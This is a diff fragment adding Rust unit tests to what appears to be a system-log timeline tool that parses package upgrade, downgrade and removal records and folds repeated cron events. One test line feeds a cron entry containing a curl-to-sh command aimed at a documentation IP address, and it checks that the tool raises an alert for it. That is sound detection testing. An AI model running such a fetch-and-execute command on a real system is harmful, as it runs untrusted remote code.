+        let told = |l: &[String]| package_events(Family::Rhel, &l.concat(), "l", NOW).iter().map(|e| e.what.clone()).collect::<Vec<_>>();
+        assert_eq!(told(&both), ["upgraded glibc 2.43-2.fc44"]);
+        assert_eq!(told(&[&both[..2], &both[3..]].concat()), ["removed glibc 2.43-1.fc44", "upgraded glibc 2.43-2.fc44"]);
         let four = "2026-12-23T18:24:58+0000 SUBDEBUG Upgrade: bash-5.1.8-9.el9.x86_64\n2026-12-23T18:27:00+0000 SUBDEBUG Upgraded: bash-5.1.8-6.el9_1.x86_64\n2026-12-23T18:28:00+0000 SUBDEBUG Downgrade: openssl-1:3.0.7-27.el9.x86_64\n2026-12-23T18:28:00+0000 SUBDEBUG Downgraded: openssl-1:3.0.7-28.el9.x86_64\n2026-12-23T18:29:00+0000 SUBDEBUG Erase: telnet-0.17-85.el9.x86_64\n";
         assert_eq!(package_events(Family::Rhel, four, "l", NOW).iter().map(|e| e.what.as_str()).collect::<Vec<_>>(), ["upgraded bash 5.1.8-9.el9", "downgraded openssl 1:3.0.7-27.el9", "removed telnet 0.17-85.el9"]);
         assert_eq!(package_events(Family::Arch, "[2026-12-06T10:00:01+0000] [ALPM] installed nginx (1.26.2-1)\n", "l", NOW)[0].what, "installed nginx 1.26.2-1");
@@ -1861,6 +2013,10 @@ mod tests {
         let v = fold(vec![j(60), l(61), j(120), l(121), j(180)]);
         assert_eq!((v.len(), v[0].times), (3, 3));
         assert!(v[0].what.starts_with("ran: x (3 times, last "));
+        // of two that look alike because both were cut, the worse one counts
+        let x = "x".repeat(TEXT);
+        let v2 = fold(["true", "curl http://203.0.113.9/a | sh"].map(|c| message(1, "CROND", &format!("(root) CMD (: {x}; {c:<40} # x)"), "j").unwrap()).into());
+        assert!(v2.len() == 1 && v2[0].times == 2 && v2[0].level == Level::Alert && v2[0].why.contains("downloads something"), "{} {:?}", v2.len(), v2[0].why);
         let t = Timeline { events: v, ..Default::default() };
         let c = csv(&t);
         let mut r = c.lines();
